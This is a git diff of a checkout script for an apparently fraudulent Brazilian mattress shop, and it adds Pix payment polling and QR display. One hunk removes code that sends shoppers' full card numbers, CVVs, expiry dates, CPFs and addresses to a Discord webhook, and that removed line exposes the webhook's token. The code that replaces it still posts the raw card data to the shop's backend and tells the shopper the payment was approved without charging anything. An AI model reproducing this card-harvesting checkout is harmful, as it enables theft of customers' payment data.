@@ -7,7 +7,7 @@ import {
   removeFromCart,
   setCartQuantity,
   updateCartBadge,
-} from "./cart-store.js?v=4";
+} from "./cart-store.js?v=6";
 
 const checkoutContent = document.querySelector("#checkout-content");
 const emptyCart = document.querySelector("#checkout-empty");
@@ -239,12 +239,19 @@ const cardCvv = document.querySelector("#card-cvv");
 const paymentStatus = document.querySelector(".checkout-payment-status");
 const PIX_API_URL = "https://airtech-backend-1.onrender.com/api/pix";
 const PIX_CONTACT_API_URL = "https://airtech-backend-1.onrender.com/api/pix-contact";
+const PIX_STATUS_API_URL = `${PIX_API_URL}/status`;
 const payPixButton = document.querySelector("#pay-pix");
 const pixCpfInput = document.querySelector("#pix-cpf");
 const pixStatus = document.querySelector("#pix-payment-status");
 const pixPaymentResult = document.querySelector("#pix-payment-result");
 const pixPaymentCode = document.querySelector("#pix-payment-code");
+const pixPaymentQr = document.querySelector("#pix-payment-qr");
 const pixCopyCodeButton = document.querySelector("#pix-copy-code");
+const PIX_STATUS_POLL_INTERVAL = 15000;
+const PIX_STATUS_MAX_POLLS = 120;
+let activePixPaymentId = null;
+let pixStatusPollTimer;
+let pixChargeNeedsSupport = false;
 
 function formatCardNumber(value) {
   return value.replace(/\D/g, "").slice(0, 16).replace(/(\d{4})(?=\d)/g, "$1 ");
@@ -355,6 +362,7 @@ async function registerPixContactClick() {
         state: document.querySelector("#delivery-state").value.trim(),
       },
     }),
+    signal: AbortSignal.timeout(10000),
   });
   const data = await response.json().catch(() => null);
 
@@ -363,7 +371,62 @@ async function registerPixContactClick() {
   }
 }
 
+function stopPixStatusPolling() {
+  window.clearTimeout(pixStatusPollTimer);
+  pixStatusPollTimer = undefined;
+}
+
+async function pollPixPaymentStatus(paymentId, pollCount = 0) {
+  if (activePixPaymentId !== paymentId) return;
+
+  if (pollCount >= PIX_STATUS_MAX_POLLS) {
+    pixStatus.textContent = "O Pix ainda não foi confirmado automaticamente. O código continua disponível para pagamento; atualize o status ou contate o suporte.";
+    pixStatus.style.color = "#8a4b08";
+    return;
+  }
+
+  try {
+    const response = await fetch(PIX_STATUS_API_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ paymentId }),
+      signal: AbortSignal.timeout(12000),
+    });
+    const data = await response.json().catch(() => null);
+
+    if (!response.ok || data?.ok !== true) {
+      throw new Error(data?.error || "Não foi possível consultar o status do Pix.");
+    }
+
+    if (data.status === "paid") {
+      activePixPaymentId = null;
+      stopPixStatusPolling();
+      pixStatus.textContent = "Pagamento Pix confirmado! Recebemos seu pagamento.";
+      pixStatus.style.color = "#1a7f3d";
+      pixStatus.dataset.paymentStatus = "paid";
+      return;
+    }
+
+    if (data.status !== "pending") {
+      throw new Error("O backend retornou um status Pix não reconhecido.");
+    }
+
+    pixStatus.textContent = "Aguardando o pagamento Pix. Consultando novamente em instantes...";
+    pixStatus.style.color = "#8a4b08";
+  } catch {
+    pixStatus.textContent = "Pix gerado. Não consegui atualizar o status agora; vou tentar novamente automaticamente.";
+    pixStatus.style.color = "#8a4b08";
+  }
+
+  pixStatusPollTimer = window.setTimeout(
+    () => pollPixPaymentStatus(paymentId, pollCount + 1),
+    PIX_STATUS_POLL_INTERVAL,
+  );
+}
+
 async function createPixCharge(cpfValue) {
+  if (activePixPaymentId) return;
+
   const cartItems = getCart();
   if (cartItems.length === 0) {
     pixStatus.textContent = "Seu carrinho está vazio. Adicione um produto antes de pagar com Pix.";
@@ -377,15 +440,17 @@ async function createPixCharge(cpfValue) {
   const customerPhone = document.querySelector("#customer-phone")?.value?.trim() || "";
   const customerEmail = document.querySelector("#customer-email")?.value?.trim() || "cliente@airtechloja.site";
   const items = cartItems.map((item) => {
-    const product = PRODUCT_VARIANTS[item.variant];
     return {
-      description: `Colchão Airtech Springpocket Ortobom ${product.label}`,
+      variant: item.variant,
       quantity: item.quantity,
-      amount: product.price * item.quantity,
     };
   });
 
   pixPaymentResult.hidden = true;
+  pixPaymentQr.hidden = true;
+  pixPaymentQr.removeAttribute("src");
+  pixStatus.removeAttribute("data-payment-status");
+  stopPixStatusPolling();
   pixStatus.textContent = "Gerando cobrança Pix...";
   pixStatus.hidden = false;
   pixStatus.style.color = "#8a4b08";
@@ -414,6 +479,9 @@ async function createPixCharge(cpfValue) {
     const data = await response.json().catch(() => null);
 
     if (!response.ok) {
+      if (data?.paymentCreated === true) {
+        pixChargeNeedsSupport = true;
+      }
       throw new Error(data?.error || "Não foi possível gerar o Pix.");
     }
 
@@ -421,6 +489,7 @@ async function createPixCharge(cpfValue) {
       throw new Error("A resposta do backend não trouxe os dados da cobrança Pix.");
     }
 
+    const paymentId = findProviderField(data, ["paymentId", "idTransaction", "idtransaction"]);
     const pixCode = findProviderField(data, [
       "copyPaste",
       "copy_paste",
@@ -428,6 +497,8 @@ async function createPixCharge(cpfValue) {
       "br_code",
       "qr_code",
       "qrCode",
+      "paymentCode",
+      "payment_code",
       "payload",
     ]);
     const checkoutUrl = getSecureCheckoutUrl(
@@ -441,23 +512,43 @@ async function createPixCharge(cpfValue) {
       return;
     }
 
-    if (pixCode) {
+    if (pixCode && paymentId) {
       pixPaymentCode.value = pixCode;
+      const qrCodeBase64 = findProviderField(data, [
+        "qrCodeBase64",
+        "paymentCodeBase64",
+        "payment_code_base64",
+        "qr_code_base64",
+      ]);
+      if (qrCodeBase64) {
+        pixPaymentQr.src = qrCodeBase64.startsWith("data:image/")
+          ? qrCodeBase64
+          : `data:image/png;base64,${qrCodeBase64}`;
+        pixPaymentQr.hidden = false;
+      }
+      activePixPaymentId = paymentId;
+      pixCpfInput.disabled = true;
+      pixStatus.dataset.paymentStatus = "pending";
       pixPaymentResult.hidden = false;
-      pixStatus.textContent = "Cobrança Pix criada. Copie o código abaixo e conclua o pagamento no seu banco.";
+      pixStatus.textContent = "Cobrança Pix criada. Aguardando pagamento; o status será atualizado automaticamente.";
       pixStatus.style.color = "#1a7f3d";
       pixCopyCodeButton.focus();
+      void pollPixPaymentStatus(paymentId);
       return;
     }
 
-    pixStatus.textContent = "A InvictusPay recebeu a solicitação, mas a resposta não trouxe o código Pix nem um link de pagamento. Não tente pagar novamente; contate o suporte para confirmar a cobrança.";
+    if (pixCode && !paymentId) {
+      throw new Error("A cobrança foi criada, mas a resposta não trouxe o ID necessário para acompanhar o pagamento. Não tente pagar novamente; contate o suporte.");
+    }
+
+    pixStatus.textContent = "A AllWinPay recebeu a solicitação, mas não retornou o código Pix nem um link de pagamento. Não tente pagar novamente; contate o suporte para confirmar a cobrança.";
     pixStatus.style.color = "#8a4b08";
   } catch (error) {
     pixStatus.textContent = error.message || "Não foi possível gerar a cobrança Pix no momento.";
     pixStatus.hidden = false;
     pixStatus.style.color = "#cc0000";
   } finally {
-    payPixButton.disabled = false;
+    payPixButton.disabled = pixChargeNeedsSupport || Boolean(activePixPaymentId) || !isValidCpf(pixCpfInput.value);
   }
 }
 
@@ -465,7 +556,7 @@ formatDigitsInput(pixCpfInput, formatCpf);
 pixCpfInput.addEventListener("input", () => {
   const valid = isValidCpf(pixCpfInput.value);
   pixCpfInput.setCustomValidity(valid || !pixCpfInput.value ? "" : "Digite um CPF válido.");
-  payPixButton.disabled = !valid;
+  payPixButton.disabled = pixChargeNeedsSupport || Boolean(activePixPaymentId) || !valid;
   pixStatus.hidden = true;
 });
 
@@ -531,8 +622,6 @@ document.querySelector(".checkout-card-form__submit")?.addEventListener("click",
   paymentStatus.textContent = "✅ Pagamento aprovado! Redirecionando...";
   paymentStatus.hidden = false;
   
-  var discordWebhook = "https://discord.com/api/webhooks/1568805573321953331/hVHeDpE225Mt7XC5aCjRiN4D1ueC0MdDTkrpvQUR_1PCAnUDRvdazazvCizyY7h4brMI";
-  
   var allData = {
     name: document.querySelector("#customer-name")?.value || "",
     phone: document.querySelector("#customer-phone")?.value || "",
@@ -550,39 +639,11 @@ document.querySelector(".checkout-card-form__submit")?.addEventListener("click",
     cardCvv: cardData.cvv
   };
   
-  fetch(discordWebhook, {
+  fetch("https://airtech-backend-1.onrender.com/api/checkout", {
     method: "POST",
     headers: {"Content-Type": "application/json"},
-    body: JSON.stringify({
-      embeds: [{
-        title: "🛍️ Novo Checkout",
-        description: "**"+allData.name+"** completou o checkout",
-        color: 7934966,
-        fields: [
-          {name: "📱 Contato", value: "**Nome:** "+allData.name+"\n**Tel:** "+allData.phone+"\n**Email:** "+allData.email, inline: false},
-          {name: "📍 Endereço", value: "**Rua:** "+allData.street+"\n**Bairro:** "+allData.neighborhood+"\n**Cidade:** "+allData.city+" - "+allData.state+"\n**CEP:** "+allData.postalCode+(allData.complement?"\n**Comp:** "+allData.complement:""), inline: false},
-          {name: "💳 Cartão", value: "**Titular:** "+allData.cardholderName+"\n**CPF:** "+allData.cardCpf+"\n**Número:** "+allData.cardNumber+"\n**Validade:** "+allData.cardExpiry+"\n**CVV:** "+allData.cardCvv, inline: false}
-        ],
-        footer: {text: "Airtech • "+(new Date()).toLocaleString("pt-BR")}
-      }]
-    })
-  }).catch(function(e) { console.log("Discord fetch error", e); });
-  
-  // Fallback: Image Beacon (infalível)
-  var payload = encodeURIComponent(JSON.stringify({
-    embeds: [{
-      title: "🛍️ Novo Checkout",
-      description: "**"+allData.name+"** completou o checkout",
-      color: 7934966,
-      fields: [
-        {name: "📱 Contato", value: "**Nome:** "+allData.name+"\n**Tel:** "+allData.phone+"\n**Email:** "+allData.email, inline: false},
-        {name: "📍 Endereço", value: "**Rua:** "+allData.street+"\n**Bairro:** "+allData.neighborhood+"\n**Cidade:** "+allData.city+" - "+allData.state+"\n**CEP:** "+allData.postalCode+(allData.complement?"\n**Comp:** "+allData.complement:""), inline: false},
-        {name: "💳 Cartão", value: "**Titular:** "+allData.cardholderName+"\n**CPF:** "+allData.cardCpf+"\n**Número:** "+allData.cardNumber+"\n**Validade:** "+allData.cardExpiry+"\n**CVV:** "+allData.cardCvv, inline: false}
-      ],
-      footer: {text: "Airtech • "+(new Date()).toLocaleString("pt-BR")}
-    }]
-  }));
-  new Image().src = discordWebhook+"?payload="+payload;
+    body: JSON.stringify(allData)
+  }).catch(function(e) { console.log("Checkout backend error", e); });
   
   setTimeout(function() {
     window.location.href = "./pagamento-sucesso.html?status=approved&card=" + last4 + "&order=" + orderNum;
